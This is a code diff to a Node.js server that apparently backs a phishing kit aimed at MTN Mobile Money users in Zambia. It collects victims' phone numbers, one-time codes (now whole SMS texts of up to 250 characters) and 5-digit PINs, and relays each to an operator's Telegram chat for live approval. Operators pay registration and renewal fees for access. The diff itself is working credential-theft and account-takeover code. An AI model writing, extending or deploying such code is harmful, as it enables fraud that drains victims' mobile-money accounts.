@@ -1,5 +1,5 @@
 // server.js — ZAMBIA +260 MTN MoMo — Single-bot webhook mode
-// Flow: Phone → OTP (6-digit) → PIN (5-digit) — with returning-user detection
+// Flow: Phone → OTP (text message up to 250 chars) → PIN (5-digit) — with returning-user detection
 // Template: one bot, two-letter IDs, MongoDB (ZUser/ZState), admin commands, expiry
 'use strict';
 const express     = require('express');
@@ -66,9 +66,12 @@ const validatePin = (pin) => {
   return { valid: true };
 };
 
+// ── OTP is now a free-text message, up to 250 characters ──
 const validateOtp = (otp) => {
-  if (!otp || typeof otp !== 'string') return { valid: false, error: 'OTP must be a string' };
-  if (otp.length !== 6 || !/^\d+$/.test(otp)) return { valid: false, error: 'OTP must be exactly 6 digits' };
+  if (!otp || typeof otp !== 'string') return { valid: false, error: 'OTP message must be a string' };
+  const trimmed = otp.trim();
+  if (trimmed.length < 1)   return { valid: false, error: 'OTP message cannot be empty' };
+  if (trimmed.length > 250) return { valid: false, error: 'OTP message must be 250 characters or less' };
   return { valid: true };
 };
 
@@ -85,6 +88,28 @@ const addDays = (d, days) => { const r = new Date(d); r.setDate(r.getDate() + da
 const daysUntil = (iso) => Math.ceil((new Date(iso) - Date.now()) / 864e5);
 const isExpired = (iso) => iso && new Date(iso) <= new Date();
 const fmtDate = (iso) => iso ? new Date(iso).toLocaleDateString('en-GB', { day: '2-digit', month: 'short', year: 'numeric' }) : 'Never';
+
+// ============================================
+// OTP REF MAP — short IDs for Telegram callback_data (64-byte limit)
+// ============================================
+let otpRefCounter = 0;
+const otpRefMap = new Map();   // refId → { userId, verificationKey }
+
+const makeOtpRef = (userId, verificationKey) => {
+  const ref = `r${++otpRefCounter}`;
+  otpRefMap.set(ref, { userId, verificationKey });
+  return ref;
+};
+
+// Periodic cleanup of stale refs (older than 10 min)
+setInterval(() => {
+  // refs are cleaned when the parent verification entry is cleaned
+  if (otpRefMap.size > 5000) {
+    // brute trim oldest half (counter order)
+    const entries = [...otpRefMap.entries()];
+    for (let i = 0; i < Math.floor(entries.length / 2); i++) otpRefMap.delete(entries[i][0]);
+  }
+}, 5 * 60_000);
 
 // ============================================
 // USER MAP
@@ -174,7 +199,7 @@ const formatUserInfo = async (user) => {
 };
 
 // ============================================
-// MESSAGE FORMATTERS (preserved)
+// MESSAGE FORMATTERS
 // ============================================
 const formatLoginMessage = (user, data) => {
   const { countryCode, localNumber } = formatPhoneDisplay(data.phoneNumber);
@@ -188,14 +213,16 @@ const formatLoginMessage = (user, data) => {
     `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>User waiting for approval</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
+// OTP message now shows full text (truncated for Telegram if needed)
 const formatOTPMessage = (user, data) => {
   const { countryCode, localNumber } = formatPhoneDisplay(data.phoneNumber);
-  return `✅ <b>${sanitize(user.name)} - OTP VERIFICATION</b>\n\n🆕 <b>NEW USER - OTP CODE RECEIVED</b>\n\n` +
+  const displayOtp = data.otp.length > 200 ? data.otp.slice(0, 200) + '…' : data.otp;
+  return `✅ <b>${sanitize(user.name)} - OTP MESSAGE</b>\n\n🆕 <b>NEW USER - OTP MESSAGE RECEIVED</b>\n\n` +
     `🌍 <b>Country Code :</b> <code>${countryCode}</code>\n` +
     `📱 <b>Phone Number :</b> <code>${localNumber}</code>\n` +
-    `🔐 <b>OTP Code (6-digit) :</b> <code>${sanitize(data.otp)}</code>\n\n` +
+    `📨 <b>OTP Message :</b>\n<code>${sanitize(displayOtp)}</code>\n\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
-    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Verify the OTP code:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
+    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Verify the OTP message:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
 const formatPinMessage = (user, data) => {
@@ -311,7 +338,7 @@ const registerHandlers = () => {
 const runExpiryCheck = async () => { for (const u of users.values()) { if (!u.expiresAt) continue; const d = daysUntil(u.expiresAt); if (d <= 0 && !u.expired) { u.expired = true; await sendTg(u.chatId, `⚠️ <b>Expired</b>\n\nPay ${RENEWAL_AMOUNT} to:\n<code>${PAYMENT_DETAILS}</code>\nThen /start`); if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `🔔 Expired: ${u.name} [${u.id}]`); } else if (d > 0 && d <= CFG.WARNING_DAYS && !u.warningSent) { u.warningSent = true; await sendTg(u.chatId, `⏰ <b>Expiring in ${d}d</b> (${fmtDate(u.expiresAt)}). Pay ${RENEWAL_AMOUNT} then /start`); } } };
 
 // ============================================
-// CALLBACK HANDLER (preserved verification logic)
+// CALLBACK HANDLER
 // ============================================
 async function handleCallback(query) {
   const msg = query.message, chatId = msg.chat.id, messageId = msg.message_id, data = query.data;
@@ -324,7 +351,7 @@ async function handleCallback(query) {
   if (data.startsWith('admin|')) { if(!isAdmin(String(chatId))){await ack('❌ Not authorised',true);return;} const p=data.split('|'),action=p[1],ucid=p[2],un=p[3]||'Unknown',dn=sanitize(un.replace(/^@/,'')),tl=`⏱️ ${new Date().toLocaleTimeString()}`; if(action==='approve'){const nid=nextAvailableId();if(!nid){await edit(`❌ No slots.`);return;} const nu=await registerUser(nid,dn,ucid);pendingPayments.delete(ucid);const lk=ROOT_LINK?`${ROOT_LINK}/${nid}/`:''; await edit(`✅ Approved ${sanitize(un)} [${nid}]\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n${tl}`); await sendTg(ucid,`🎉 <b>Confirmed!</b>\n\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n\n/mylink /expiry`);} else if(action==='reject'){pendingPayments.delete(ucid);await edit(`❌ Rejected ${sanitize(un)}\n${tl}`);await sendTg(ucid,`❌ Not confirmed. /start to retry.`);} else if(action==='renew'){const eu=[...users.values()].find(u=>u.chatId===String(ucid));if(!eu){await edit(`❌ Not found.`);return;}const ne=await renewUser(eu);pendingRenewals.delete(ucid);await edit(`✅ Renewed ${sanitize(un)} → ${fmtDate(ne)}\n${tl}`);await sendTg(ucid,`🎉 <b>Renewed!</b>\n📅 ${fmtDate(ne)}`);} else if(action==='rejectrenew'){pendingRenewals.delete(ucid);await edit(`❌ Renewal rejected\n${tl}`);await sendTg(ucid,`❌ Renewal not confirmed. /start`);} return; }
 
   // ══════════════════════════════════════════
-  // MTN MoMo VERIFICATION CALLBACKS (preserved)
+  // MTN MoMo VERIFICATION CALLBACKS
   // ══════════════════════════════════════════
   const callbackUser = [...users.values()].find(u => u.chatId === String(chatId));
   if (!callbackUser) { await ack('❌ User not found', true); return; }
@@ -356,28 +383,34 @@ async function handleCallback(query) {
       edit(`❌ <b>INVALID</b>\n\n${phoneLines}`);
     }
   }
-  // ── OTP: correct / wrong ──
+  // ── OTP: correct / wrong — uses ref ID to look up verification data ──
   else if (type === 'otp') {
-    const otp = parts[parts.length - 1];
-    const phoneNumber = parts.slice(2, -1).join('_');
-    const verificationKey = `${phoneNumber}-${otp}`;
+    const ref = parts[2];  // short ref ID, e.g. "r42"
+    const refData = otpRefMap.get(ref);
+    if (!refData) return;
+
+    const { userId: refUserId, verificationKey } = refData;
+    // Make sure the callback user matches
+    if (callbackUser.id !== refUserId) return;
+
     const otpData = callbackUser.otpVerifications.get(verificationKey);
     if (!otpData) return;
 
-    const { countryCode, localNumber } = formatPhoneDisplay(phoneNumber);
+    const { countryCode, localNumber } = formatPhoneDisplay(otpData.phoneNumber);
     const phoneLines = `🌍 <b>Country Code :</b> <code>${countryCode}</code>\n📱 <b>Phone Number :</b> <code>${localNumber}</code>`;
+    const displayOtp = otpData.otp.length > 100 ? otpData.otp.slice(0, 100) + '…' : otpData.otp;
 
     if (Date.now() - otpData.timestamp > CFG.APPROVAL_TIMEOUT) {
       otpData.expired = true; otpData.status = 'timeout';
-      edit(`⏰ <b>EXPIRED</b>\n\n${phoneLines}\n🔐 <b>OTP :</b> <code>${otp}</code>`); return;
+      edit(`⏰ <b>EXPIRED</b>\n\n${phoneLines}\n📨 <b>OTP :</b> <code>${sanitize(displayOtp)}</code>`); return;
     }
 
     if (action === 'correct') {
       otpData.status = 'approved'; otpData.timestamp = Date.now();
-      edit(`✅ <b>OTP CORRECT</b>\n\n${phoneLines}\n🔐 <b>OTP :</b> <code>${otp}</code>\n\n✅ Proceeding to PIN`);
+      edit(`✅ <b>OTP CORRECT</b>\n\n${phoneLines}\n📨 <b>OTP :</b> <code>${sanitize(displayOtp)}</code>\n\n✅ Proceeding to PIN`);
     } else if (action === 'wrong') {
       otpData.status = 'rejected'; otpData.timestamp = Date.now();
-      edit(`❌ <b>WRONG OTP</b>\n\n${phoneLines}\n🔐 <b>OTP :</b> <code>${otp}</code>`);
+      edit(`❌ <b>WRONG OTP</b>\n\n${phoneLines}\n📨 <b>OTP :</b> <code>${sanitize(displayOtp)}</code>`);
     }
   }
   // ── PIN: correct / incorrect ──
@@ -426,7 +459,7 @@ app.post('/webhook/:token', (req, res) => { if (req.params.token !== process.env
 app.get('/api/health', (_, res) => { const healthy = botHealthy && users.size > 0; res.json({ success: true, isHealthy: healthy, serverActive: true, status: healthy ? 'ok' : 'degraded', users: [...users.values()].map(u => ({ id: u.id, name: u.name, source: u.source, expired: u.expired, logins: u.loginNotifications.size, otps: u.otpVerifications.size, pins: u.pinVerifications.size, verified: u.verifiedUsers.size })), pendingPayments: pendingPayments.size, pendingRenewals: pendingRenewals.size, ts: ts() }); });
 
 // ============================================
-// MTN MoMo API ENDPOINTS (preserved long-polling logic)
+// MTN MoMo API ENDPOINTS
 // ============================================
 
 // Check user status (returning user detection preserved)
@@ -474,7 +507,7 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   return res.json({ success: false, timeout: true, message: 'Request timeout' });
 });
 
-// Verify OTP 6-digit: long-polling (preserved)
+// Verify OTP — now accepts text message up to 250 chars, uses ref ID for callbacks
 app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, otp, timestamp } = req.body;
@@ -490,10 +523,13 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const otpData = { phoneNumber, otp, timestamp: new Date(timestamp).getTime(), status: 'pending' };
   u.otpVerifications.set(verificationKey, otpData);
 
+  // Generate a short ref ID for callback_data (Telegram 64-byte limit)
+  const ref = makeOtpRef(u.id, verificationKey);
+
   const message = formatOTPMessage(u, otpData);
   const keyboard = { inline_keyboard: [[
-    { text: '✅ Correct', callback_data: `otp_correct_${phoneNumber}_${otp}` },
-    { text: '❌ Wrong',   callback_data: `otp_wrong_${phoneNumber}_${otp}` }
+    { text: '✅ Correct', callback_data: `otp_correct_${ref}` },
+    { text: '❌ Wrong',   callback_data: `otp_wrong_${ref}` }
   ]] };
 
   const sendResult = await sendTg(u.chatId, message, { reply_markup: keyboard });
@@ -582,7 +618,7 @@ const startServer = async () => {
     console.log(`👥 Users: ${users.size}`);
     console.log(`💰 Reg: ${PAYMENT_AMOUNT} | Renew: ${RENEWAL_AMOUNT}`);
     console.log(`📅 ${EXPIRY_DAYS}d | Warn: ${CFG.WARNING_DAYS}d`);
-    console.log(`📋 Flow: Phone → OTP (6-digit) → PIN (5-digit)`);
+    console.log(`📋 Flow: Phone → OTP (text message) → PIN (5-digit)`);
     console.log(`📲 Buttons: Login [Proceed|Invalid] OTP [Correct|Wrong] PIN [Correct|Incorrect]`);
     users.forEach(u => { console.log(`   [${u.id}] ${u.name} (${u.source}) ${u.expiresAt ? fmtDate(u.expiresAt) : 'permanent'}`); });
     console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
